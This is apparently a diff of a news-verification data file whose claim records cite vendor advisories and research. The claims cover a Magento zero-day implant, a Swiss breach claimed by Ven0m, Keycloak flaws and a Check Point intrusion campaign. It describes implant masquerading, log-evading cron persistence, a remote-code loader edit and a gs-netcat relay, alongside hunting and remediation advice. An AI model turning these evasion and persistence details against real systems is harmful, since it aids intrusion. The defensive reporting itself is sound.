+    text: "On the network side, a web-tier host that only needs outbound HTTPS emitting bursts of server-mode UDP datagrams to port 123 is not a legitimate NTP client, and filtering by process name fails once the implant has renamed itself to that daemon."
+    tags: [scope]
+    why: remediated-entry
+    fetch: cache
+    passages:
+      - "https://security-hub.ncsc.admin.ch/#/posts/12915 :: …merce (impact not yet confirmed by Adobe) - All current versions are reportedly affected, including the latest release. - ##### VULNERABILITY DETAILS: - **Prerequisites:** Network access to the store; GraphQL endpoint reachable (primary observed attack vector). - **Impact Details:** Deploys a Rust implant disguised as a legitimate process (`[kworker/u:8:0]`…"
+      - "https://sansec.io/research/stylesmuggler-0day :: …The name is chosen to beat the obvious hunt. Anyone filtering UDP port 123 traffic will be tempted to exclude `chronyd` as the legitimate time daemon, and that exclusion hides this build completely. Two things separate the implant from a real NTP client. It emits nine 48-byte datagrams about 10 milliseconds apart every 60 seconds, where a real client sends…"
+  - claim_id: "723cbe9d44"
+    entry: 2026-09-08/stylesmuggler-cve-2026-75650-magento-adobe-commerce-rce
+    surface: "body"
+    kind: derived
+    text: "then assume compromise until proven otherwise: hunt for the masquerading process and for a cron entry that bypasses `crontab`'s logging, check `vendor/magento/framework/App/View.php` against the release's copy, search `var/log/system.log` and `var/log/exception.log` as well as `var/report/` for template payloads, and follow Adobe's full credential-rotation checklist, starting with the store's encryption key, for any host where one is found, since rotating the key alone does not invalidate anything an attacker already read."
+    tags: [fix]
+    why: remediated-entry
+    fetch: cache
+    passages:
+      - "https://sansec.io/research/stylesmuggler-0day :: …entials**: Follow Adobe's rotation checklist, starting with the encryption key. Patching closes the hole but does not clean a store that was already hit. Stores were being exploited for three days before the hotfix existed, so scan before you assume you are in the clear. ## Check your store A solid indicator is a malicious background process, disguised as `[…"
+      - "https://helpx.adobe.com/security/products/magento/apsb26-146.html :: …everity rating and CWE category when a release includes systemic fixes. ### Note Authentication required to exploit: The vulnerability is (or is not) exploitable without credentials. ### Acknowledgements Adobe would like to thank the following researchers for reporting these issues and working with Adobe to help protect our customers: - 0x0.eth (0x0doteth) —…"
+  - claim_id: "86c4b63c3a"
+    entry: 2026-09-08/stylesmuggler-cve-2026-75650-magento-adobe-commerce-rce
+    surface: "section 2026-12-20T15:35:30Z"
+    kind: cited
+    text: "Adobe's bulletin lists Adobe Commerce 2.4.4 to 2.4.9, Magento Open Source 2.4.6 to 2.4.9 and Adobe Commerce B2B 1.3.3 to 1.5.3 as affected; the 2.4.4 to 2.4.9 range for every product is Sansec's ("
+    urls: ["https://helpx.adobe.com/security/products/magento/apsb26-146.html", "https://sansec.io/research/stylesmuggler-0day"]
+    tags: [version, scope]
+    why: remediated-entry
+    fetch: cache
+    passages:
+      - "https://helpx.adobe.com/security/products/magento/apsb26-146.html :: …y code execution. Adobe is aware of CVE-2026-75650 being exploited in the wild. ### Affected Versions **Product** **Version** **Platform** 2.4.8-2026-aug and earlier 2.4.7-2026-aug and earlier 2.4.6-2026-aug and earlier 2.4.5-2026-aug and earlier 2.4.4-2026-aug and earlier 1.5.2-2026-aug and earlier 1.4.2-2026-aug and earlier 1.3.4-2026-aug and earlier 1.3.3…"
+      - "https://sansec.io/research/stylesmuggler-0day :: …against the `2026-aug` releases of Adobe Commerce 2.4.4 to 2.4.9, Magento Open Source 2.4.4 to 2.4.9, and Adobe Commerce B2B 1.3.3 to 1.5.3. Older versions in those branches are affected too, but the patch is unverified there. Adobe publishes nothing for the 2.2 and 2.3 branches or for 2.4.0 to 2.4.3, which are out of support. Scandiweb has [backported the…"
+  - claim_id: "5ee91bccec"
+    entry: 2026-09-08/stylesmuggler-cve-2026-75650-magento-adobe-commerce-rce
+    surface: "section 2026-12-20T15:35:30Z"
+    kind: cited
+    text: "Sansec's page, as read on 2026-12-20, adds attempts that poison `var/log/system.log` and `var/log/exception.log` and a store compromised on September 9 with the gs-netcat relay, the WraithC2 remote-access tool and an edit to Magento's `vendor/magento/framework/App/View.php` that loads remote code, a chain it calls a different approach, while it still reports no indication that the implant's backdoor was weaponized ("
+    urls: ["https://sansec.io/research/stylesmuggler-0day"]
+    tags: [date]
+    why: changed
+    fetch: cache
+    passages:
+      - "https://sansec.io/research/stylesmuggler-0day :: …pub/media -type f -name '*.php' ``` ## A different post-exploitation toolkit A store compromised on September 9 had a different approach. First, gs-netcat, from the Global Socket Toolkit, dropped as `pub/defunct` and removed 26 seconds later, with a second copy running from `defunct` in the store root. The file `defunct.dat` contains the relay password. Seco…"
+  - claim_id: "d0e3f443cf"
+    entry: 2026-09-08/stylesmuggler-cve-2026-75650-magento-adobe-commerce-rce
+    surface: "section 2026-12-20T15:35:30Z"
+    kind: cited
+    text: "The page no longer gives interim advice to disable GraphQL, and it adds that Blockstrap (CVE-2026-103849), a CVSS 10.0 bypass of the hotfix fixed in Adobe's APSB26-153 on 2026-10-13, is not stopped by the StyleSmuggler hotfix alone ("
+    urls: ["https://sansec.io/research/stylesmuggler-0day"]
+    tags: [date, cvss, fix]
+    why: remediated-entry
+    fetch: cache
+    passages:
+      - "https://sansec.io/research/stylesmuggler-0day :: …ring ``` ## Further reading - [Blockstrap](https://sansec.io/research/blockstrap-magento-rce) (CVE-2026-103849) is a CVSS 10.0 bypass of this patch, fixed in Adobe bulletin APSB26-153 on October 13, 2026. Applying the StyleSmuggler hotfix alone does not stop it. - [Damien Retzinger](https://github.com/damienwebdev) of Graycore published an [in-depth analysis…"
+  - claim_id: "9e6ca5d6f1"
+    entry: 2026-09-08/stylesmuggler-cve-2026-75650-magento-adobe-commerce-rce
+    surface: "record 2026-12-20T15:35:30Z"
+    kind: record-summary
+    text: "Adobe's bulletin lists Magento Open Source 2.4.6 to 2.4.9, not 2.4.4 to 2.4.9, which is Sansec's range. Sansec's revised page adds log-file poisoning variants and a store compromised on September 9 with a different post-exploitation toolkit, still reports no indication that the implant's backdoor was weaponized, no longer advises disabling GraphQL, and says the hotfix alone does not stop the Blockstrap bypass fixed in APSB26-153."
+    tags: [date, version, exploitation, revision, fix]
+    why: changed
+    fetch: cache
+    passages:
+      - "https://sansec.io/research/stylesmuggler-0day :: …ring ``` ## Further reading - [Blockstrap](https://sansec.io/research/blockstrap-magento-rce) (CVE-2026-103849) is a CVSS 10.0 bypass of this patch, fixed in Adobe bulletin APSB26-153 on October 13, 2026. Applying the StyleSmuggler hotfix alone does not stop it. - [Damien Retzinger](https://github.com/damienwebdev) of Graycore published an [in-depth analysis…"
+      - "https://helpx.adobe.com/security/products/magento/apsb26-146.html :: …arlier 2.4.4-2026-aug and earlier 1.5.2-2026-aug and earlier 1.4.2-2026-aug and earlier 1.3.4-2026-aug and earlier 1.3.3-2026-aug and earlier 2.4.8-2026-aug and earlier 2.4.7-2026-aug and earlier 2.4.6-2026-aug and earlier ### Solution Adobe categorizes these updates with the following [priority ratings](https://www.adobe.com/trust/security/bulletins-and-adv…"
+  - claim_id: "b1827d87bc"
+    entry: 2026-12-16/btee-sa-confirms-an-intrusion-at-its-developer-s-hosting
+    surface: "headline"
+    kind: frontmatter
+    text: "Valais staff federation FMEP confirms an attack on its IT provider; Ven0m ties its archives to the BTEE SA claim"
+    tags: [modality]
+    why: class-sweep
+    fetch: cache
+    passages:
+      - "https://frenchbreaches.com/alertes/jm-contactless-cyberattaque-fuite-donnees-festivals-suisse-mxv8dig6yhf9q9do59k :: …s annoncés en libre téléchargement Le groupe cybercriminel Ven0m, déjà à l'origine de la revendication visant le prestataire aéroportuaire suisse BTEE SA, annonce la diffusion d'une nouvelle archive attribuée à JM Contactless et à son système de gestion des carnets de fête. L'annonce présente les volumes suivants : - 65 197 fichiers ; - 3,4 Go de données ; -…"
+      - "https://frenchbreaches.com/alertes/valais-kimai-fuite-donnees-salaries-communes-mxuyw7aa1un3lguxk7 :: …d'autres divulgations de données attribuées au piratage de JM Contactless, dont celles concernant le tunnel du Grand-Saint-Bernard et la Fédération des magistrats, des enseignants et du personnel de l'État du Valais (FMEP). Les cybercriminels affirment avoir compromis plus de 30 projets hébergés par ce prestataire suisse. À ce stade, aucune confirmation publ…"
+  - claim_id: "1af9e66492"
+    entry: 2026-12-16/btee-sa-confirms-an-intrusion-at-its-developer-s-hosting
+    surface: "sourcing_note"
+    kind: frontmatter
+    text: "BTEE SA's statement is read through FrenchBreaches' report of it, and the claims about the stolen data originate with Ven0m, whose archives FrenchBreaches and Cyberattaque.org analysed. The FMEP confirmed the attack on its IT provider in its own notice of 2026-12-16; the link Ven0m draws to BTEE's developer is unconfirmed."
+    tags: [date, modality]
+    why: class-sweep
+    fetch: cache
+    passages:
+      - "https://www.fmep.ch/information-concernant-un-incident-de-cybersecurite/ :: date_published: \"2026-12-16\" # JSON-LD datePublished date_modified: \"2026-12-16\" # JSON-LD dateModified ## Information concernant un incident de cybersécurité La FMEP a informé ses membres, au travers d’une newsletter, un incident de cybersécurité ayant indirectement affecté sa base de données. Des mesures ont été prises afin d’évaluer la situation et de ren…"
+      - "https://frenchbreaches.com/alertes/btee-sa-cyberattaque-fuite-donnees-mxp0d4hyaosgpmvc7xo :: …un prestataire suisse. Lire l'article lié ➔](https://frenchbreaches.com/blog/btee-cyberattaque-fuite-donnees-aeroports-paris-cdg-orly) Si cette alerte vous a plu, n’hésitez pas à nous suivre sur **X**, **LinkedIn** et **Telegram** pour plus de contenus exclusifs.…"
+  - claim_id: "04a5bac362"
+    entry: 2026-12-16/btee-sa-confirms-an-intrusion-at-its-developer-s-hosting
+    surface: "summary"
+    kind: frontmatter
+    text: "The Swiss airport-safety company BTEE SA confirmed on 2026-12-14 an intrusion at its external developer's infrastructure on Infomaniak servers that affected its AWHM application, not its own systems. Ven0m says a dedicated server holds data of about 30 organisations and has published archives it attributes to the Swiss provider JM Contactless SA. The Valais staff federation FMEP confirmed on 2026-12-16 that its IT provider was attacked on 2026-12-09 and that member data may have been extracted; the link to BTEE's developer is Ven0m's claim, and no access vector is disclosed."
+    tags: [date, count, modality, attribution]
+    why: class-sweep
+    fetch: cache
+    passages:
+      - "https://frenchbreaches.com/alertes/jm-contactless-cyberattaque-fuite-donnees-festivals-suisse-mxv8dig6yhf9q9do59k :: …ant des entreprises et organisations suisses. FrenchBreaches avait notamment consacré une enquête au piratage de BTEE SA, dont une application utilisée dans le secteur aéroportuaire a été touchée par une intrusion chez un prestataire informatique externe. Les pirates affirment que les données attribuées à JM Contactless proviennent de la même infrastructure…"
+      - "https://www.fmep.ch/information-concernant-un-incident-de-cybersecurite/ :: date_published: \"2026-12-16\" # JSON-LD datePublished date_modified: \"2026-12-16\" # JSON-LD dateModified ## Information concernant un incident de cybersécurité La FMEP a informé ses membres, au travers d’une newsletter, un incident de cybersécurité ayant indirectement affecté sa base de données. Des mesures ont été prises afin d’évaluer la situation et de ren…"
+  - claim_id: "63541f63d1"
+    entry: 2026-12-16/btee-sa-confirms-an-intrusion-at-its-developer-s-hosting
+    surface: "section 2026-12-20T04:32:51Z"
+    kind: cited
+    text: "FrenchBreaches analysed a 43.7 MB archive that Ven0m says it released after compromising JM Contactless SA; it carries data Ven0m attributes to the federation of magistrates, teachers and staff of the State of Valais (FMEP), with 19,975 distinct e-mail strings, 8,373 of them on the Valais State domain and its subdomains; FrenchBreaches found nothing establishing that the cantonal administration's own systems were compromised ("
+    urls: ["https://frenchbreaches.com/alertes/f-d-ration-des-magistrats-des-enseignants-et-du-personnel-de-l-tat-du-valais-fmep-mxuyp6adbr3r46eou3u"]
+    tags: [attribution, fix]
+    why: class-sweep
+    fetch: cache
+    passages:
+      - "https://frenchbreaches.com/alertes/f-d-ration-des-magistrats-des-enseignants-et-du-personnel-de-l-tat-du-valais-fmep-mxuyp6adbr3r46eou3u :: …é, le 19 décembre 2026, la diffusion de la base de données de la fédération à la suite du piratage de JM Contactless SA, une entreprise technologique suisse. FrenchBreaches a analysé l'archive diffusée par les pirates, d'une taille de 43,7 Mo, et identifié **19 975 chaînes distinctes correspondant à des adresses e-mail, dont 8 373 associées au domaine de l'É…"
+  - claim_id: "ad05bc31a7"
+    entry: 2026-12-16/btee-sa-confirms-an-intrusion-at-its-developer-s-hosting
+    surface: "section 2026-12-20T04:32:51Z"
+    kind: cited
+    text: "), and the FMEP had confirmed on 2026-12-16 that its IT provider, which manages its member database, was attacked on 2026-12-09 and that part of that database may have been extracted ("
+    urls: ["https://www.fmep.ch/information-concernant-un-incident-de-cybersecurite/"]
+    tags: [date, modality]
+    why: class-sweep
+    fetch: cache
+    passages:
+      - "https://www.fmep.ch/information-concernant-un-incident-de-cybersecurite/ :: date_published: \"2026-12-16\" # JSON-LD datePublished date_modified: \"2026-12-16\" # JSON-LD dateModified ## Information concernant un incident de cybersécurité La FMEP a informé ses membres, au travers d’une newsletter, un incident de cybersécurité ayant indirectement affecté sa base de données. Des mesures ont été prises afin d’évaluer la situation et de ren…"
+  - claim_id: "ac02221070"
+    entry: 2026-12-16/btee-sa-confirms-an-intrusion-at-its-developer-s-hosting
+    surface: "section 2026-12-20T15:15:13Z"
+    kind: cited
+    text: "In a notice of 2026-12-16 it says its IT provider, which manages its member database, was hit by a cyberattack on 2026-12-09 that started in another client's environment and touched several organisations using its services, that it learned of it on 2026-12-14, and that part of the database (names, birth dates, private addresses, e-mail addresses and, for some members, profession) may have been extracted, while bank data and passwords are not concerned on present information ("
+    urls: ["https://www.fmep.ch/information-concernant-un-incident-de-cybersecurite/"]
+    tags: [date, modality]
+    why: class-sweep
+    fetch: cache
+    passages:
+      - "https://www.fmep.ch/information-concernant-un-incident-de-cybersecurite/ :: …ncident, initialement lié à l’environnement de l’un de ses autres clients, a également touché plusieurs organisations utilisant ses services, dont la FMEP. C’est le 14 décembre que la FMEP a pris connaissance de la situation. ###### **Quelles données sont potentiellement concernées ?** Selon les informations communiquées, une partie des données de la base de…"
+  - claim_id: "885520c092"
+    entry: 2026-12-16/btee-sa-confirms-an-intrusion-at-its-developer-s-hosting
+    surface: "section 2026-12-20T15:15:13Z"
+    kind: uncited
+    text: "The FMEP had in fact confirmed the incident."
+    why: class-sweep
+    fetch: cache
+    passages:
+      - "https://frenchbreaches.com/alertes/jm-contactless-cyberattaque-fuite-donnees-festivals-suisse-mxv8dig6yhf9q9do59k :: …oints et avantages de fidélité, Mots de passe hachés, Coordonnées, Données de facturation, Informations financieres - Date de l’incident 20/12/2026 - Statut Revendication crédible, non confirmée - Secteur Technologie - Source [frenchbreaches.com](https://frenchbreaches.com/blog/piratage-festivals-suisse-jm-contactless-liste-evenements) ## Cyberattaque en Sui…"
+      - "https://frenchbreaches.com/alertes/valais-kimai-fuite-donnees-salaries-communes-mxuyw7aa1un3lguxk7 :: …té, Mots de passe hachés, coordonnées personnelles, Données de facturation, Horaires de travail, Tarifs horaires et données de facturation, Historiques des activités - Date de l’incident 19/12/2026 - Statut Revendication crédible, non confirmée - Secteur public ## Des données professionnelles de centaines de salariés valaisans exposées **Horaires de travail,…"
+  - claim_id: "ac4883b2ff"
+    entry: 2026-12-16/btee-sa-confirms-an-intrusion-at-its-developer-s-hosting
+    surface: "section 2026-12-20T15:15:13Z"
+    kind: uncited
+    text: "The FMEP does not name the provider, so the link Ven0m draws to BTEE's developer remains its claim."
+    tags: [modality]
+    why: class-sweep
+    fetch: cache
+    passages:
+      - "https://frenchbreaches.com/alertes/jm-contactless-cyberattaque-fuite-donnees-festivals-suisse-mxv8dig6yhf9q9do59k :: …s annoncés en libre téléchargement Le groupe cybercriminel Ven0m, déjà à l'origine de la revendication visant le prestataire aéroportuaire suisse BTEE SA, annonce la diffusion d'une nouvelle archive attribuée à JM Contactless et à son système de gestion des carnets de fête. L'annonce présente les volumes suivants : - 65 197 fichiers ; - 3,4 Go de données ; -…"
+    mentions:  # absence claim: every mention of its terms on the cached body
+      - "https://frenchbreaches.com/alertes/jm-contactless-cyberattaque-fuite-donnees-festivals-suisse-mxv8dig6yhf9q9do59k :: Ven0m ×1: «…ires. ## Plus de 65 000 fichiers annoncés en libre téléchargement Le groupe cybercriminel Ven0m, déjà à l'origine de la revendication visant le prestataire aéroportuaire suisse BTEE SA,…»"
+      - "https://frenchbreaches.com/alertes/f-d-ration-des-magistrats-des-enseignants-et-du-personnel-de-l-tat-du-valais-fmep-mxuyp6adbr3r46eou3u :: Ven0m ×1: «…nchBreaches Trois jours après cette communication officielle, le groupe de cybercriminels Ven0m a revendiqué, le 19 décembre 2026, la diffusion de la base de données de la fédération à…»"
+      - "https://frenchbreaches.com/alertes/btee-sa-cyberattaque-fuite-donnees-mxp0d4hyaosgpmvc7xo :: Ven0m ×1: «…## Les données de 62 aéroports revendiquées Le 13 décembre 2026, le groupe cybercriminel Ven0m a revendiqué la compromission de données concernant 62 aéroports à travers le monde, dont…»"
+      - "https://frenchbreaches.com/alertes/valais-kimai-fuite-donnees-salaries-communes-mxuyw7aa1un3lguxk7 :: Ven0m ×1: «…uration. ## Deux communes et plusieurs entreprises concernées Le groupe de cybercriminels Ven0m affirme avoir récupéré les données de plusieurs clients du prestataire informatique suiss…»"
+      - "https://frenchbreaches.com/alertes/valais-kimai-fuite-donnees-salaries-communes-mxuyw7aa1un3lguxk7 :: FMEP ×1: «…ard et la Fédération des magistrats, des enseignants et du personnel de l'État du Valais (FMEP). Les cybercriminels affirment avoir compromis plus de 30 projets hébergés par ce prestat…» · the raw page has 2: grep `other` too"
+      - "https://frenchbreaches.com/alertes/jm-contactless-cyberattaque-fuite-donnees-festivals-suisse-mxv8dig6yhf9q9do59k :: BTEE ×2: «…el Ven0m, déjà à l'origine de la revendication visant le prestataire aéroportuaire suisse BTEE SA, annonce la diffusion d'une nouvelle archive attribuée à JM Contactless et à son systè…» | «…organisations suisses. FrenchBreaches avait notamment consacré une enquête au piratage de BTEE SA, dont une application utilisée dans le secteur aéroportuaire a été touchée par une int…»"
+  - claim_id: "b84ce3c5c9"
+    entry: 2026-12-16/btee-sa-confirms-an-intrusion-at-its-developer-s-hosting
+    surface: "record 2026-12-20T15:15:13Z"
+    kind: record-summary
+    text: "The FMEP confirmed the attack on its IT provider in its own notice of 2026-12-16, without naming the provider."
+    tags: [date]
+    why: class-sweep
+    fetch: cache
+    passages:
+      - "https://www.fmep.ch/information-concernant-un-incident-de-cybersecurite/ :: date_published: \"2026-12-16\" # JSON-LD datePublished date_modified: \"2026-12-16\" # JSON-LD dateModified ## Information concernant un incident de cybersécurité La FMEP a informé ses membres, au travers d’une newsletter, un incident de cybersécurité ayant indirectement affecté sa base de données. Des mesures ont été prises afin d’évaluer la situation et de ren…"
+    mentions:  # absence claim: every mention of its terms on the cached body
+      - "https://frenchbreaches.com/alertes/valais-kimai-fuite-donnees-salaries-communes-mxuyw7aa1un3lguxk7 :: FMEP ×1: «…ard et la Fédération des magistrats, des enseignants et du personnel de l'État du Valais (FMEP). Les cybercriminels affirment avoir compromis plus de 30 projets hébergés par ce prestat…» · the raw page has 2: grep `other` too"
+      - "https://www.fmep.ch/information-concernant-un-incident-de-cybersecurite/ :: FMEP ×5: «…6-12-16\" # JSON-LD dateModified ## Information concernant un incident de cybersécurité La FMEP a informé ses membres, au travers d’une newsletter, un incident de cybersécurité ayant in…» | «…utres clients, a également touché plusieurs organisations utilisant ses services, dont la FMEP. C’est le 14 décembre que la FMEP a pris connaissance de la situation. ###### **Quelles d…» (+3 more: grep the page for them) · the raw page has 23: grep `other` too"
+      - "https://frenchbreaches.com/alertes/f-d-ration-des-magistrats-des-enseignants-et-du-personnel-de-l-tat-du-valais-fmep-mxuyp6adbr3r46eou3u :: FMEP ×9: «…anisation Fédération des magistrats, des enseignants et du personnel de l'État du Valais (FMEP) - Données exposées noms et prénoms, Date de naissance, Sexe/genre, Adresse postale, Adre…» | «…sées **La Fédération des magistrats, des enseignants et du personnel de l'État du Valais (FMEP) confirme avoir été touchée par une cyberattaque visant son prestataire informatique. Fre…» (+7 more: grep the page for them)"
+  - claim_id: "1da720e3ee"
+    entry: 2026-12-19/cve-2026-127227-red-hat-keycloak-external-identity-brokering
+    surface: "actions[0]"
+    kind: frontmatter
+    text: "Update every Keycloak realm that brokers an external identity provider or uses the WebAuthn passwordless authenticator to 26.8.3 (Red Hat build of Keycloak to 26.4.19 or 26.6.10, Red Hat Single Sign-On to 7.6.15)."
+    tags: [version, scope]
+    why: changed
+    fetch: cache
+    passages:
+      - "https://censys.com/advisory/cve-2026-127227/ :: …26.6, and Red Hat Single Sign-On 7.6, in deployments configured with external identity brokering | | **Vulnerable Software Versions** | Upstream Keycloak before 26.8.3 (the project names 26.8.2 and has published no lower bound); Red Hat build of Keycloak 26.4 before 26.4.19; Red Hat build of Keycloak 26.6 before 26.6.10; Red Hat Single Sign-On 7.6 before 7.…"
+      - "https://access.redhat.com/security/cve/CVE-2026-114461 :: …6-28, rhbk/keycloak-rhel9-operator:26.6-29 | | Red Hat build of Keycloak 26.6.10 | RHSA-2026:115628 | 2026-12-15 | keycloak-services, rhbk/keycloak-rhel9 | | Red Hat Single Sign-On 7.6.15 | RHSA-2026:115640 | 2026-12-15 | keycloak-services | | Red Hat Single Sign-On 7.6 for RHEL 7 | RHSA-2026:115635 | 2026-12-15 | rh-sso7-keycloak-0:18.0.22-1.redhat_00002.1.…"
+  - claim_id: "91497b70e2"
+    entry: 2026-12-19/cve-2026-127227-red-hat-keycloak-external-identity-brokering
+    surface: "cves[CVE-2026-114461]"
+    kind: frontmatter
+    text: "{\"id\": \"CVE-2026-114461\", \"cvss\": \"8.1\", \"status\": [\"patch-available\"], \"affected\": \"Realms using the WebAuthn passwordless authenticator, on Keycloak builds without the 26.8.3 fix (the release notes state no range), Red Hat build of Keycloak 26.4 before 26.4.19 and 26.6 before 26.6.10, and Red Hat Single Sign-On 7.6 before 7.6.15\", \"fixed\": \"Keycloak 26.8.3 (2026-12-15); Red Hat build of Keycloak 26.4.19 and 26.6.10; Red Hat Single Sign-On 7.6.15\", \"auth\": \"post-auth\", \"vector\": \"zero-click\"}"
+    tags: [date, version, cvss, fix]
+    why: changed
+    fetch: cache
+    passages:
+      - "https://access.redhat.com/security/cve/CVE-2026-114461 :: # CVE-2026-114461 (Red Hat) Public date: 2026-12-15T14:30:00Z Red Hat severity: Important · CVSS 3 8.1 (CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:H/I:H/A:N) · CWE-287 ## Description A flaw was found in the WebAuthn Passwordless Authenticator component of Keycloak, which provides secure, password-free login capabilities. The issue occurs when the system fails to ver…"
+      - "https://censys.com/advisory/cve-2026-127227/ :: …in the wild. | | **Patch Status** | Fixed in Keycloak 26.8.3 (December 15, 2026), Red Hat build of Keycloak 26.4.19 and 26.6.10, and Red Hat Single Sign-On 7.6.15, with matching RPM and container builds in Red Hat’s errata of December 15, 2026. Red Hat lists no mitigation. | ## Censys Queries [Platform](https://platform.censys.io/search?q=web.software%3A%28v…"
+  - claim_id: "14a6fb38f3"
+    entry: 2026-12-19/cve-2026-127227-red-hat-keycloak-external-identity-brokering
+    surface: "rating"
+    kind: frontmatter
+    text: "{\"classification\": {\"credibility\": 2, \"reliability\": \"A\"}, \"event_date\": \"2026-12-15\", \"priority\": \"high\", \"techniques\": [\"T1190\", \"T1078\"], \"verification\": \"multi-source\"}"
+    tags: [date]
+    why: class-sweep
+    fetch: cache
+    passages:
+      - "https://www.keycloak.org/2026/12/keycloak-2683-released :: date_published: \"2026-12-15\" # JSON-LD datePublished December 15 2026 To download the release go to [Keycloak downloads](https://www.keycloak.org/downloads.html). When the `par` feature is disabled, OpenID Connect discovery no longer advertises the pushed authorization request endpoint, including its mTLS alias, or `require_pushed_authorization_requests`. Di…"
+      - "https://advisories.ncsc.nl/advisory?id=NCSC-2026-0593 :: …updates uitgebracht om de kwetsbaarheid te verhelpen. Zie bijgevoegde referenties voor meer informatie. ## Kans medium ## Schade high ## Weaknesses CWE-841 Improper Enforcement of Behavioral Workflow ## Products - vers:unknown/* ## Vulnerabilities - CVE-2026-127227 · CVSS 9.6 CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:C/C:H/I:H/A:N · A critical vulnerability in Keycloak…"
+  - claim_id: "174510f1e4"
+    entry: 2026-12-19/cve-2026-127227-red-hat-keycloak-external-identity-brokering
+    surface: "body"
+    kind: cited
+    text: "The same builds are exposed through CVE-2026-114461 where a realm uses the WebAuthn passwordless authenticator ("
+    urls: ["https://access.redhat.com/security/cve/CVE-2026-114461"]
+    why: changed
+    fetch: cache
+    passages:
+      - "https://access.redhat.com/security/cve/CVE-2026-114461 :: # CVE-2026-114461 (Red Hat) Public date: 2026-12-15T14:30:00Z Red Hat severity: Important · CVSS 3 8.1 (CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:H/I:H/A:N) · CWE-287 ## Description A flaw was found in the WebAuthn Passwordless Authenticator component of Keycloak, which provides secure, password-free login capabilities. The issue occurs when the system fails to ver…"
+  - claim_id: "d693551944"
+    entry: 2026-12-19/cve-2026-127227-red-hat-keycloak-external-identity-brokering
+    surface: "section 2026-12-20T15:50:14Z"
+    kind: cited
+    text: "Red Hat's page for CVE-2026-114461 heads it Important with CVSS 3.1 8.1, exploitable over the network with low privileges and no user interaction, while its statement assesses the severity as Critical because the flaw allows a 0-click account takeover by a low-privileged attacker ("
+    urls: ["https://access.redhat.com/security/cve/CVE-2026-114461"]
+    tags: [cvss, modality, exploitation]
+    why: remediated-entry
+    fetch: cache
+    passages:
+      - "https://access.redhat.com/security/cve/CVE-2026-114461 :: # CVE-2026-114461 (Red Hat) Public date: 2026-12-15T14:30:00Z Red Hat severity: Important · CVSS 3 8.1 (CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:H/I:H/A:N) · CWE-287 ## Description A flaw was found in the WebAuthn Passwordless Authenticator component of Keycloak, which provides secure, password-free login capabilities. The issue occurs when the system fails to ver…"
+  - claim_id: "0c23680466"
+    entry: 2026-12-19/cve-2026-127227-red-hat-keycloak-external-identity-brokering
+    surface: "section 2026-12-20T15:50:14Z"
+    kind: cited
+    text: "The page places the flaw in the WebAuthn Passwordless Authenticator component and lists fixed releases of Red Hat build of Keycloak 26.4.19 and 26.6.10 and Red Hat Single Sign-On 7.6.15 ("
+    urls: ["https://access.redhat.com/security/cve/CVE-2026-114461"]
+    tags: [version, fix]
+    why: changed
+    fetch: cache
+    passages:
+      - "https://access.redhat.com/security/cve/CVE-2026-114461 :: …6-28, rhbk/keycloak-rhel9-operator:26.6-29 | | Red Hat build of Keycloak 26.6.10 | RHSA-2026:115628 | 2026-12-15 | keycloak-services, rhbk/keycloak-rhel9 | | Red Hat Single Sign-On 7.6.15 | RHSA-2026:115640 | 2026-12-15 | keycloak-services | | Red Hat Single Sign-On 7.6 for RHEL 7 | RHSA-2026:115635 | 2026-12-15 | rh-sso7-keycloak-0:18.0.22-1.redhat_00002.1.…"
+  - claim_id: "ba7282ac29"
+    entry: 2026-12-19/cve-2026-127227-red-hat-keycloak-external-identity-brokering
+    surface: "record 2026-12-20T15:50:14Z"
+    kind: record-summary
+    text: "Red Hat's page for CVE-2026-114461 gives a CVSS 3.1 score of 8.1 with low privileges required and a severity of Important, while its statement assesses the flaw as Critical, a 0-click account takeover by a low-privileged attacker; it places the flaw in the WebAuthn Passwordless Authenticator and lists fixed Red Hat builds of Keycloak 26.4.19 and 26.6.10 and Red Hat Single Sign-On 7.6.15."
+    tags: [version, cvss, modality, fix]
+    why: changed
+    fetch: cache
+    passages:
+      - "https://access.redhat.com/security/cve/CVE-2026-114461 :: # CVE-2026-114461 (Red Hat) Public date: 2026-12-15T14:30:00Z Red Hat severity: Important · CVSS 3 8.1 (CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:H/I:H/A:N) · CWE-287 ## Description A flaw was found in the WebAuthn Passwordless Authenticator component of Keycloak, which provides secure, password-free login capabilities. The issue occurs when the system fails to ver…"
+      - "https://censys.com/advisory/cve-2026-127227/ :: …source reports exploitation in the wild. | | **Patch Status** | Fixed in Keycloak 26.8.3 (December 15, 2026), Red Hat build of Keycloak 26.4.19 and 26.6.10, and Red Hat Single Sign-On 7.6.15, with matching RPM and container builds in Red Hat’s errata of December 15, 2026. Red Hat lists no mitigation. | ## Censys Queries [Platform](https://platform.censys.io…"
+  - claim_id: "177b47efbc"
+    entry: 2026-11-25/greynoise-gt13-check-point-management-servers
+    surface: "headline"
+    kind: frontmatter
+    text: "GT13 held access to Check Point management servers in at least 22 organisations into November; check audit logs"
+    tags: [count]
+    why: class-sweep
+    fetch: cache
+    passages:
+      - "https://www.bleepingcomputer.com/news/security/hackers-compromise-check-point-servers-in-22-organizations/ :: …e activity as GT13 and confirmed it was ongoing between October 17 and November 2, when their visibility ended. However, given the threat actor's persistent access to Check Point devices, they believe the campaign remains active. GreyNoise says the 22 victim organizations are spread across 17 countries, and show no clear evidence of specific targeting. They…"
+      - "https://www.greynoise.io/blog/check-point-security-management-servers-intrusion-campaign :: …discovered an intrusion campaign targeting Check Point Security Management Servers, with confirmed attack activity between October 17th and November 2nd, 2026, impacting at least 22 distinct organizations globally. - We are tracking this set of threat activity as GreyNoise Threat 13 (GT13) which represents adversary infrastructure, tools and post-exploitatio…"
+  - claim_id: "59a3fdbb82"
+    entry: 2026-11-25/greynoise-gt13-check-point-management-servers
+    surface: "summary"
+    kind: frontmatter
+    text: "GreyNoise reports that an actor it tracks as GT13 had persistent access to 24 Check Point Security Management servers in at least 22 organisations in 17 countries and territories, not Switzerland, government among seven named sectors, with confirmed activity from 2026-10-17 to 2026-11-02. The actor used a script for the SmartConsole authentication bypass CVE-2026-16232, which Check Point confirms and which has been fixed since July, to launch over 100 management tasks, copying the firewall database and the certificate authority. GreyNoise does not know how the actor first got in or who it is, and expects the campaign to be ongoing."
+    tags: [date, count, fix]
+    why: class-sweep
+    fetch: cache
+    passages:
